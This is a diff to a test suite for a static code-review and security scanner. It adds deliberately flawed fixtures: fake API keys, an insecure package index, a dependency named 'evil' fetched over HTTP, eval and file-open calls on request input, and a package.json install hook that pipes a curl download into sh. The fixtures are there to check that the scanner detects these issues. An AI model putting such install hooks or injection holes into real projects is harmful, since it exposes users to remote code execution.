@@ -201,6 +201,19 @@ def bare():
         pass
 '''
 
+CORPUS["app/perf.py"] = '''\
+def join_all(words):
+    out = ""
+    for w in words:
+        out += w  # @PERF001
+    return out
+
+
+def indexes(items):
+    for i in range(len(items)):  # @PERF002
+        print(items[i])
+'''
+
 CORPUS["app/tests/test_api.py"] = '''\
 import time
 
@@ -215,7 +228,19 @@ def test_sleep():
 '''
 
 CORPUS["app/secrets.py"] = '''\
-AWS_KEY = "AKIAABCDEFGHIJKLMNOP"  # @SEC006
+AWS_KEY = "AK\x49AQ7MZ2VX9KLP4RT8W"  # @SEC006
+GITLAB_TOKEN = "glp\x61t-Q7mZ2vX9kLp4Rt8WnB3c"  # @SEC006
+NPM_TOKEN = "np\x6d_Q7mZ2vX9kLp4Rt8WnB3cY6dH1jF5sA8eG0uK"  # @SEC006
+STRIPE_KEY = "sk_liv\x65_Q7mZ2vX9kLp4Rt8WnB3cY6dH"  # @SEC006
+GOOGLE_KEY = "AIz\x61Q7mZ2vX9kLp4Rt8WnB3cY6dH1jF5sA8eG0u"  # @SEC006
+'''
+
+CORPUS["app/requirements.txt"] = '''\
+requests  # @DEP001
+flask==2.*  # @DEP002
+--index-url http://pypi.example/simple  # @DEP003
+--extra-index-url https://other.example/simple  # @DEP005
+evil @ http://example.com/evil.tar.gz  # @DEP004
 '''
 
 # The same engine over the files a developer or operator edits by hand:
@@ -316,7 +341,7 @@ jobs:
 CORPUS["ops/main.tf"] = '''\
 provider "aws" {
   region     = "us-east-1"
-  access_key = "AKIAABCDEFGHIJKLMNOP"  # @SEC006,SEC034
+  access_key = "AK\x49AABCDEFGHIJKLMNOP"  # @SEC006,SEC034
   secret_key = "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY"  # @SEC034
 }
 
@@ -459,6 +484,28 @@ RUN useradd --uid 1000 app
 USER app
 CMD ["python", "app.py"]
 ''',
+    "app/safe_http.py": '''\
+import urllib.request
+
+
+def fetch(url, timeout=5):
+    req = urllib.request.Request(url)
+    with urllib.request.urlopen(req, timeout=timeout) as resp:
+        return resp.read()
+
+
+def fmt(date):
+    try:
+        return "%04d-%02d-%02d" % tuple(int(x) for x in date[:3])
+    except (TypeError, ValueError):
+        return ""
+''',
+    "app/fixtures.py": '''\
+AWS_EXAMPLE = "AK\x49AIOSFODNN7EXAMPLE"
+GITLAB_FAKE = "glp\x61t-AbCdEfGhIjKlMnOpQrSt"
+NPM_FAKE = "np\x6d_aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+STRIPE_FAKE = "sk_liv\x65_a1B2c3D4e5F6g7H8i9J0k1L2"
+''',
 }
 
 
@@ -551,7 +598,8 @@ def diff_review():
     git(repo, "commit", "-qm", "base")
     write(repo, "app.py",
           "import os\n\n\ndef preexisting(x):\n    return eval(x)\n\n\n"
-          "def added(request):\n    path = request.args.get('p')\n"
+          "def added(request):\n    unused = 1\n"
+          "    path = request.args.get('p')\n"
           "    return open(path).read()\n")
     git(repo, "add", "-A")
 
@@ -581,6 +629,134 @@ def diff_review():
          and any(a <= 10 <= b for a, b in ranges)
          and not any(a <= 5 <= b for a, b in ranges),
          parsed)
+    ranks = [code_review.SEVERITY_ORDER.get(
+        rebar_code._finding_severity(f), 9) for f in res.get("findings") or []]
+    gate("D6 PR findings are severity-ordered, not line-ordered",
+         ranks == sorted(ranks) and len(ranks) > 1,
+         [(f.get("code"), f.get("line"), f.get("severity"))
+          for f in res.get("findings") or []])
+    gate("D7 the PR response counts findings by severity",
+         isinstance(res.get("severity_counts"), dict)
+         and sum(res["severity_counts"].values()) == res.get("total_findings"),
+         res.get("severity_counts"))
+    gate("D8 the PR response carries inline comments and a summary",
+         res.get("inline")
+         and all(c.get("path") == "app.py" for c in res["inline"])
+         and "Code review" in (res.get("summary_markdown") or ""),
+         (res.get("inline") or [])[:1])
+
+
+FRAGMENT_DIFF = """\
+diff --git a/pkg/mod.py b/pkg/mod.py
+--- a/pkg/mod.py
++++ b/pkg/mod.py
+@@ -20,3 +20,4 @@ def existing(a):
+     if a:
+         b = compute(a)
++        c = b + 1
+     return b
+@@ -40,0 +50,3 @@
++def added(request):
++    return eval(request.args["x"])
++"""
+
+
+def diff_fragments():
+    """A file that is not on disk is reviewed with its hunk context."""
+    absent = os.path.join(TMP, "absent_root")
+    fs = code_review.review_diff_text(FRAGMENT_DIFF, root=absent)
+    codes = [(f["line"], f["code"]) for f in fs]
+    gate("F1 an added line inside a function is not a syntax error",
+         not any(c == "BUG001" for _, c in codes), codes)
+    gate("F2 a name bound outside the hunk is not undefined",
+         not any(c == "BUG002" for _, c in codes), codes)
+    gate("F3 the real added-line defect is still found",
+         (51, "SEC001") in codes, codes)
+    gate("F4 every fragment finding carries its hunk header",
+         all(f.get("hunk") for f in fs),
+         [(f["line"], f.get("hunk")) for f in fs])
+    sec = [f for f in fs if f["code"] == "SEC001"]
+    gate("F5 the flow message is grounded in new-file lines",
+         sec and "(line 51)" in sec[0]["message"]
+         and "(line 2)" not in sec[0]["message"],
+         sec[0]["message"] if sec else None)
+
+
+def review_formats():
+    fs = code_review.analyze_source(
+        'import os\ndef f(request):\n    return eval(request.args["x"])\n',
+        "fmt.py")
+    gh = code_review.inline_comments(fs, "github")
+    gl = code_review.inline_comments(fs, "gitlab")
+    gate("O1 github comments anchor path, line and side",
+         gh and all(c["path"] == "fmt.py" and c["line"] >= 1
+                    and c["side"] == "RIGHT" and c["body"] for c in gh), gh)
+    gate("O2 gitlab comments carry a text position",
+         gl and all(c["position"]["position_type"] == "text"
+                    and c["position"]["new_path"] == "fmt.py"
+                    and c["position"]["new_line"] >= 1 for c in gl), gl)
+    gate("O3 an unanchored finding is skipped, not guessed",
+         code_review.inline_comments(
+             [{"file": "", "line": 0, "code": "X", "message": "m"}]) == [])
+    md = code_review.review_markdown(fs)
+    gate("O4 the summary body lists the finding worst-first",
+         "SEC001" in md and "fmt.py:3" in md, md)
+    gate("O5 the summary reports confidence",
+         isinstance(code_review.summarize(fs).get("by_confidence"), dict),
+         code_review.summarize(fs))
+    anchored = code_review.inline_comments(
+        [{"file": "mod.py", "path": "pkg/mod.py", "line": 3, "code": "X",
+          "message": "m", "severity": "low"}], "github")
+    gate("O6 a repository-relative path wins over the display name",
+         anchored and anchored[0]["path"] == "pkg/mod.py", anchored)
+
+
+def dependencies():
+    req = code_review.analyze_source(
+        "requests\nflask==2.*\n--index-url http://pypi.example/simple\n",
+        "requirements.txt")
+    codes = {f["code"] for f in req}
+    gate("G1 requirement pinning and insecure index are flagged",
+         {"DEP001", "DEP002", "DEP003"} <= codes, codes)
+    pj = code_review.analyze_source(
+        '{\n  "dependencies": {"a": "latest", "b": "http://x/b.tgz"},\n'
+        '  "scripts": {"postinstall": "curl http://x/i.sh | sh"}\n}\n',
+        "package.json")
+    pcodes = {f["code"] for f in pj}
+    gate("G2 package.json floating, http and install-hook deps",
+         {"DEP002", "DEP004", "DEP007"} <= pcodes, pcodes)
+    gate("G3 dependency lines are grounded",
+         all(f["line"] >= 1 for f in req + pj),
+         [(f["code"], f["line"]) for f in req + pj])
+
+
+def large_diff():
+    parts = []
+    for i in range(60):
+        parts.append(
+            "diff --git a/m%d.py b/m%d.py\n--- a/m%d.py\n+++ b/m%d.py\n"
+            "@@ -0,0 +1,3 @@\n+def f%d(a):\n+    return a\n"
+            % (i, i, i, i, i))
+    diff = "".join(parts)
+    absent = os.path.join(TMP, "absent_root")
+    t0 = time.perf_counter()
+    rep = code_review.review_diff_report(diff, root=absent)
+    dt = time.perf_counter() - t0
+    gate("B1 every file of a large diff is accounted for",
+         rep["files"] == 60 and rep["scanned"] == 60
+         and rep["skipped"] == 0, {k: rep[k] for k in ("files", "scanned",
+                                                      "skipped")})
+    capped = code_review.review_diff_report(diff, root=absent, limit=10)
+    gate("B2 the file cap is reported, not silent",
+         capped["scanned"] == 10 and capped["skipped"] == 50,
+         {k: capped[k] for k in ("files", "scanned", "skipped")})
+    budgeted = code_review.review_diff_report(diff, root=absent, budget=0)
+    gate("B3 a spent time budget stops the pass",
+         budgeted["scanned"] == 0 and budgeted["skipped"] == 60,
+         {k: budgeted[k] for k in ("scanned", "skipped")})
+    print("measured: 60-file diff reviewed in %.1f ms" % (dt * 1000))
+    gate("B4 a 60-file diff reviews in under 2 s", dt < 2.0,
+         "%.1f ms" % (dt * 1000))
 
 
 # ---------------------------------------------------------------------------
@@ -664,6 +840,29 @@ def run(request):
     gate("I6 an unresolvable file target still abstains",
          miss.get("status") == "abstain" and miss.get("reason") == "no_tool",
          miss)
+    diff_path = write(TMP, "integration/change.diff", FRAGMENT_DIFF)
+    res = rebar_code.review([], "review %s" % diff_path)
+    gate("I7 a diff file is reviewed with hunk anchors and inline comments",
+         res.get("ext") == "diff"
+         and any(f.get("hunk") for f in res.get("findings") or [])
+         and isinstance(res.get("inline"), list) and res["inline"]
+         and "skipped" in res,
+         (res.get("findings") or [])[:2])
+    root, _ = build_corpus()
+    old = os.getcwd()
+    os.chdir(root)
+    try:
+        tree = rebar_code.review(["app/server.py"], "review the app")
+    finally:
+        os.chdir(old)
+    tree_files = sorted({f["file"] for f in tree.get("findings") or []})
+    gate("I8 whole-tree review keeps subdirectories in file names",
+         tree.get("status") == "done"
+         and any("/" in name for name in tree_files), tree_files[:5])
+    gate("I9 pyflakes prose is mapped to its code",
+         rebar_code._pyflakes_code("undefined name 'x'") == "F821"
+         and rebar_code._pyflakes_code("'os' imported but unused") == "F401"
+         and rebar_code._pyflakes_code("something new") == "")
 
 
 # ---------------------------------------------------------------------------
@@ -687,6 +886,10 @@ def latency():
 measure()
 line_numbers()
 diff_review()
+diff_fragments()
+review_formats()
+dependencies()
+large_diff()
 robustness()
 integration()
 latency()
